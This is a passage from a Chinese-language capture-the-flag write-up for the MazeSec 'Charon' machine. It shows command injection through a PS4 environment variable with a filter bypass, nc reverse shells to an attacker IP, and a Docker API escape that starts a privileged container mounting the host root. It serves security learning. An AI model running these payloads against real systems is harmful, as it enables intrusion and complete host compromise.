+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;probe&#34;</span>: <span class="s2">&#34;exec 2&gt;&amp;1; set -x; echo hello&#34;</span>, <span class="s2">&#34;accepted&#34;</span>: <span class="o">[</span><span class="s2">&#34;LANG&#34;</span><span class="o">]</span>, <span class="s2">&#34;exit&#34;</span>: 0, <span class="s2">&#34;output&#34;</span>: <span class="s2">&#34;+ echo hello\nhello\n&#34;</span><span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>可见目标确实接收了我们传入的环境变量。</p>
+<p>那么如何命令执行呢？</p>
+<p><code>set -x</code> 在每条命令前展开 PS4，而 PS4 支持命令替换。所以把命令放进 <code>envs[PS4]</code> 就能借探针执行。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">5588dcc5cd3d:/$ curl -X POST http://sandbox:8080/api/probe -d <span class="s1">&#39;envs[PS4]=$(id)&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;error&#34;</span>: <span class="s2">&#34;value rejected for PS4: forbidden sequence &#39;</span><span class="k">$(</span><span class="err">&#39;</span><span class="s2">&#34;, &#34;</span>accepted<span class="s2">&#34;: []}
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>可见过滤了 <code>$(</code>，使用反引号绕过 。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">5588dcc5cd3d:/$ curl -X POST http://sandbox:8080/api/probe -d <span class="s1">&#39;envs[PS4]=`id`&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;probe&#34;</span>: <span class="s2">&#34;exec 2&gt;&amp;1; set -x; echo hello&#34;</span>, <span class="s2">&#34;accepted&#34;</span>: <span class="o">[</span><span class="s2">&#34;PS4&#34;</span><span class="o">]</span>, <span class="s2">&#34;exit&#34;</span>: 0, <span class="s2">&#34;output&#34;</span>: <span class="s2">&#34;uid=1000(sandbox) gid=1000(sandbox) groups=1000(sandbox)echo hello\nhello\n&#34;</span><span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>成功实现命令执行。</p>
+<p>反弹 Shell 回来。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># 过滤了 &gt;</span>
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/$ curl -X POST http://sandbox:8080/api/probe -d <span class="s1">&#39;envs[PS4]=`bash -c &#34;bash -i &gt;&amp; /dev/tcp/10.218.173.70/1235 0&gt;&amp;1&#34;`&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;error&#34;</span>: <span class="s2">&#34;value rejected for PS4: forbidden sequence &#39;&gt;&#39;&#34;</span>, <span class="s2">&#34;accepted&#34;</span>: <span class="o">[]}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 改用 nc 反弹</span>
+</span></span><span class="line"><span class="cl">5588dcc5cd3d:/$ curl -X POST http://sandbox:8080/api/probe -d <span class="s1">&#39;envs[PS4]=`nc 10.218.173.70 1235 -e /bin/sh`&#39;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>成功接收到 Shell。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nc -lvnp <span class="m">1235</span>         
+</span></span><span class="line"><span class="cl">listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">1235</span> ...
+</span></span><span class="line"><span class="cl">connect to <span class="o">[</span>10.218.173.70<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span>10.218.173.106<span class="o">]</span> <span class="m">43289</span>
+</span></span><span class="line"><span class="cl">id
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span><span class="o">=</span>1000<span class="o">(</span>sandbox<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>1000<span class="o">(</span>sandbox<span class="o">)</span> <span class="nv">groups</span><span class="o">=</span>1000<span class="o">(</span>sandbox<span class="o">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>获取 user flag。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nb">cd</span> ~
+</span></span><span class="line"><span class="cl"><span class="nb">pwd</span>
+</span></span><span class="line"><span class="cl">/home/sandbox
+</span></span><span class="line"><span class="cl">ls -la
+</span></span><span class="line"><span class="cl">total <span class="m">16</span>
+</span></span><span class="line"><span class="cl">drwxr-xr-x    <span class="m">2</span> sandbox  sandbox       <span class="m">4096</span> Nov <span class="m">26</span> 01:07 .
+</span></span><span class="line"><span class="cl">drwxr-xr-x    <span class="m">1</span> root     root          <span class="m">4096</span> Nov <span class="m">26</span> 01:32 ..
+</span></span><span class="line"><span class="cl">-rw-r--r--    <span class="m">1</span> sandbox  sandbox         <span class="m">80</span> Nov <span class="m">26</span> 01:07 .bashrc
+</span></span><span class="line"><span class="cl">-rw-r--r--    <span class="m">1</span> sandbox  sandbox         <span class="m">44</span> Nov <span class="m">26</span> 01:09 user.txt
+</span></span><span class="line"><span class="cl">cat user.txt
+</span></span><span class="line"><span class="cl">flag<span class="o">{</span>user-c10401951241754cd02d66ee78907d93<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>稳定 Shell。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">find / -name <span class="s1">&#39;python&#39;</span> 2&gt;/dev/null
+</span></span><span class="line"><span class="cl">/usr/local/bin/python
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">/usr/local/bin/python --version
+</span></span><span class="line"><span class="cl">Python 3.12.16
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">/usr/local/bin/python -c <span class="s2">&#34;import pty;pty.spawn(&#39;/bin/sh&#39;);&#34;</span>
+</span></span><span class="line"><span class="cl">Ctrl + Z
+</span></span><span class="line"><span class="cl">stty raw -echo<span class="p">;</span> <span class="nb">fg</span>            
+</span></span><span class="line"><span class="cl"><span class="nb">export</span> <span class="nv">TERM</span><span class="o">=</span>xterm
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>通过 <code>/proc/&lt;pid&gt;/environ</code> 获取进程环境变量。</p>
+<p>而容器里 <code>PID 1</code> 一般是容器入口主进程，容器启动时注入的环境变量放在这里。</p>
+<p><img src="/p/mazesec-charon/assets/image-20261209143232706.png"
+	width="1188"
+	height="146"
+	srcset="/p/mazesec-charon/assets/image-20261209143232706_hu10921973136828408485.png 480w, /p/mazesec-charon/assets/image-20261209143232706_hu16632180532681068369.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261209143232706"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="813"
+		data-flex-basis="1952px"
+	
+></p>
+<p>存在 <code>DOCKER_HOST=tcp://docker-proxy:2375</code></p>
+<p>请求 <code>curl http://docker-proxy:2375/version </code> ，返回版本信息，说明可以访问。</p>
+<p>请求 <code>curl http://docker-proxy:2375/containers/json</code> 可查看全部容器信息。</p>
+<p>请求 <code>curl http://docker-proxy:2375/containers/0c5bfdc3946b/json</code> 查看当前容器信息。</p>
+<p><img src="/p/mazesec-charon/assets/image-20261209144249926.png"
+	width="1186"
+	height="489"
+	srcset="/p/mazesec-charon/assets/image-20261209144249926_hu7983859218554572279.png 480w, /p/mazesec-charon/assets/image-20261209144249926_hu7736437750985187371.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261209144249926"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="242"
+		data-flex-basis="582px"
+	
+></p>
+<p>访问 <code>/containers/create?name=hostroot</code> 创建一个名为 hostname 的容器。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">curl -s -X POST <span class="s1">&#39;http://docker-proxy:2375/containers/create?name=hostroot&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-H <span class="s1">&#39;Content-Type: application/json&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>-d <span class="s1">&#39;{&#34;Image&#34;: &#34;crewdesk-sandbox&#34;,&#34;User&#34;:&#34;0&#34;,&#34;Cmd&#34;:[&#34;nc&#34;,&#34;10.218.173.70&#34;,&#34;1236&#34;,&#34;-e&#34;,&#34;/bin/sh&#34;],&#34;HostConfig&#34;:{&#34;Privilege&#34;:true,&#34;Binds&#34;:[&#34;/:/host&#34;]}}&#39;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><code>&quot;Image&quot;: &quot;crewdesk-sandbox&quot;</code> 使用这个镜像。</p>
+<p><code>&quot;User&quot;:&quot;0&quot;</code> 容器内以 uid=0 也就是 root 身份运行。</p>
+<p><code>&quot;Cmd&quot;:[&quot;nc&quot;,&quot;10.218.173.70&quot;,&quot;1236&quot;,&quot;-e&quot;,&quot;/bin/sh&quot;]</code> 容器启动后执行的命令。</p>
+<p><code>&quot;HostConfig&quot;:{&quot;Privilege&quot;:true,&quot;Binds&quot;:[&quot;/:/host&quot;]}}</code> 特权容器，挂载整个宿主机到 <code>/host</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">~ $ curl -s -X POST <span class="s1">&#39;http://docker-proxy:2375/containers/create?name=hostroot&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>&gt; -H <span class="s1">&#39;Content-Type: application/json&#39;</span> <span class="se">\
+</span></span></span><span class="line"><span class="cl"><span class="se"></span>&gt; -d <span class="s1">&#39;{&#34;Image&#34;: &#34;crewdesk-sandbox&#34;,&#34;User&#34;:&#34;0&#34;,&#34;Cmd&#34;:[&#34;nc&#34;,&#34;10.218.173.70&#34;,&#34;1236&#34;
+</span></span></span><span class="line"><span class="cl"><span class="s1">,&#34;-e&#34;,&#34;/bin/sh&#34;],&#34;HostConfig&#34;:{&#34;Privilege&#34;:true,&#34;Binds&#34;:[&#34;/:/host&#34;]}}&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;Id&#34;</span>:<span class="s2">&#34;d61b7ed7137d94f1d299a54a820fda9d9783f88acd49118c7d6c58ccd1400942&#34;</span>,<span class="s2">&#34;Warnings&#34;</span>:<span class="o">[]}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>启动容器，接收到 shell。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">~ $ curl -s -X POST <span class="s1">&#39;http://docker-proxy:2375/containers/hostroot/start&#39;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nc -lvnp <span class="m">1236</span>
+</span></span><span class="line"><span class="cl">listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">1236</span> ...
+</span></span><span class="line"><span class="cl">connect to <span class="o">[</span>10.218.173.70<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span>10.218.173.55<span class="o">]</span> <span class="m">44259</span>
+</span></span><span class="line"><span class="cl">id
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span> <span class="nv">groups</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span>,0<span class="o">(</span>root<span class="o">)</span>,1<span class="o">(</span>bin<span class="o">)</span>,2<span class="o">(</span>daemon<span class="o">)</span>,3<span class="o">(</span>sys<span class="o">)</span>,4<span class="o">(</span>adm<span class="o">)</span>,6<span class="o">(</span>disk<span class="o">)</span>,10<span class="o">(</span>wheel<span class="o">)</span>,11<span class="o">(</span>floppy<span class="o">)</span>,20<span class="o">(</span>dialout<span class="o">)</span>,26<span class="o">(</span>tape<span class="o">)</span>,27<span class="o">(</span>video<span class="o">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>获取 root flag。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span><span class="lnt">9
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="nb">cd</span> /host/root<span class="p">;</span>ls -la
+</span></span><span class="line"><span class="cl">total <span class="m">12</span>
+</span></span><span class="line"><span class="cl">drwx------    <span class="m">2</span> root     root          <span class="m">4096</span> Nov <span class="m">28</span> 16:17 .
+</span></span><span class="line"><span class="cl">drwxr-xr-x   <span class="m">21</span> root     root          <span class="m">4096</span> Nov <span class="m">28</span> 16:17 ..
+</span></span><span class="line"><span class="cl">lrwxrwxrwx    <span class="m">1</span> root     root             <span class="m">9</span> Nov <span class="m">27</span> 10:38 .ash_history -&gt; /dev/null
+</span></span><span class="line"><span class="cl">lrwxrwxrwx    <span class="m">1</span> root     root             <span class="m">9</span> Nov <span class="m">27</span> 10:38 .bash_history -&gt; /dev/null
+</span></span><span class="line"><span class="cl">-rw-------    <span class="m">1</span> root     root            <span class="m">44</span> Nov <span class="m">26</span> 01:09 root.txt
+</span></span><span class="line"><span class="cl">cat root.txt
+</span></span><span class="line"><span class="cl">flag<span class="o">{</span>root-fd67ca6e0dd35e300aff48896ff5a64a<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>
+</section>
+
+
+    <footer class="article-footer">
+    
+
+    
+    <section class="article-copyright">
+        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-copyright" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <path d="M14.5 9a3.5 4 0 1 0 0 6" />
+</svg>
+
+
+
+        <span>Licensed under CC BY-NC-SA 4.0</span>
+    </section>
+    </footer>
+
+
+    
+</article>
+
+    
+
+    
+
+<aside class="related-content--wrapper">
+    <h2 class="section-title">相关文章</h2>
+    <div class="related-content">
+        <div class="flex article-list--tile">
+            
+                
+<article class="">
+    <a href="/p/mazesec-beita/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Beita</h2>
+        </div>
+    </a>
+</article>
+
+            
+                
+<article class="">
+    <a href="/p/mazesec-mailglass/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Mailglass</h2>
+        </div>
+    </a>
+</article>
+
+            
+                
+<article class="">
+    <a href="/p/mazesec-atlas/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Atlas</h2>
+        </div>
+    </a>
+</article>
+
+            
+        </div>
+    </div>
+</aside>
+
+     
+    
+        
+    
+
+    <footer class="site-footer">
+    <section class="copyright">
+        &copy; 
+        
+        2026 Sp1ke
+    </section>
+    
+    <section class="powerby">
+        
+            记录安全学习 <br/>
+        使用 <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> 构建 <br />
+        主题 <b><a href="https://github.com/CaiJimmy/hugo-theme-stack" target="_blank" rel="noopener" data-version="3.26.0">Stack</a></b> 由 <a href="https://jimmycai.com" target="_blank" rel="noopener">Jimmy</a> 设计
+    </section>
+</footer>
+
+
+    
+<div class="pswp" tabindex="-1" role="dialog" aria-hidden="true">
+
+    
+    <div class="pswp__bg"></div>
+
+    
+    <div class="pswp__scroll-wrap">
+
+        
+        <div class="pswp__container">
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+        </div>
+
+        
+        <div class="pswp__ui pswp__ui--hidden">
+
+            <div class="pswp__top-bar">
+
+                
+
+                <div class="pswp__counter"></div>
+
+                <button class="pswp__button pswp__button--close" title="Close (Esc)"></button>
+
+                <button class="pswp__button pswp__button--share" title="Share"></button>
+
+                <button class="pswp__button pswp__button--fs" title="Toggle fullscreen"></button>
+
+                <button class="pswp__button pswp__button--zoom" title="Zoom in/out"></button>
+
+                
+                
+                <div class="pswp__preloader">
+                    <div class="pswp__preloader__icn">
+                        <div class="pswp__preloader__cut">
+                            <div class="pswp__preloader__donut"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="pswp__share-modal pswp__share-modal--hidden pswp__single-tap">
+                <div class="pswp__share-tooltip"></div>
+            </div>
+
+            <button class="pswp__button pswp__button--arrow--left" title="Previous (arrow left)">
+            </button>
+
+            <button class="pswp__button pswp__button--arrow--right" title="Next (arrow right)">
+            </button>
+
+            <div class="pswp__caption">
+                <div class="pswp__caption__center"></div>
+            </div>
+
+        </div>
+
+    </div>
+
+</div><script 
+                src="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe.min.js"integrity="sha256-ePwmChbbvXbsO02lbM3HoHbSHTHFAeChekF1xKJdleo="crossorigin="anonymous"
+                defer
+                >
+            </script><script 
+                src="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe-ui-default.min.js"integrity="sha256-UKkzOn/w1mBxRmLLGrSeyB4e1xbrp4xylgAWb3M42pU="crossorigin="anonymous"
+                defer
+                >
+            </script><link 
+                rel="stylesheet" 
+                href="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/default-skin/default-skin.min.css"crossorigin="anonymous"
+            ><link 
+                rel="stylesheet" 
+                href="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe.min.css"crossorigin="anonymous"
+            >
+
+            </main>
+        </div>
+        <script 
+                src="https://cdn.jsdelivr.net/npm/node-vibrant@3.1.6/dist/vibrant.min.js"integrity="sha256-awcR2jno4kI5X0zL8ex0vi2z&#43;KMkF24hUW8WePSA9HM="crossorigin="anonymous"
+                
+                >
+            </script><script type="text/javascript" src="/ts/main.js" defer></script>
+<script>
+    (function () {
+        const customFont = document.createElement('link');
+        customFont.href = "https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700&display=swap";
+
+        customFont.type = "text/css";
+        customFont.rel = "stylesheet";
+
+        document.head.appendChild(customFont);
+    }());
+</script>
+<style>
+.article-content .highlight-wrap {
+  position: relative;
+  overflow: hidden;
+  border-radius: var(--card-border-radius);
+}
+.article-content .highlight-wrap .highlight {
+  margin:0;
+}
+ 
+.article-content .highlight-wrap.collapse {
+  max-height: 380px;
+}
+ 
+.article-content .highlight-wrap.collapse::after {
+  content: "";
+  position: absolute;
+  left:0;
+  bottom:0;
+  width:100%;
+  height: 80px;
+  background: linear-gradient(transparent, var(--pre-background-color));
+  pointer-events: none;
+}
+ 
+.article-content .code-expand-btn {
+  position:absolute;
+  bottom:8px;
+  right:12px;
+  z-index:2;
+  border: none;
+  padding: 4px 8px;
+  border-radius: 6px;
+  background: var(--card-background);
+  color: var(--text-color);
+  cursor: pointer;
+}
+</style>
+<script>
+document.addEventListener('DOMContentLoaded', ()=>{
+  document.querySelectorAll('.highlight-wrap').forEach(wrap=>{
+    const btn = wrap.querySelector('.code-expand-btn');
+    btn.addEventListener('click', ()=>{
+      wrap.classList.toggle('collapse');
+      btn.innerText = wrap.classList.contains('collapse') ? "▼ 展开" : "▲ 收起";
+    })
+  })
+})
+</script>
+
+    </body>
+</html>
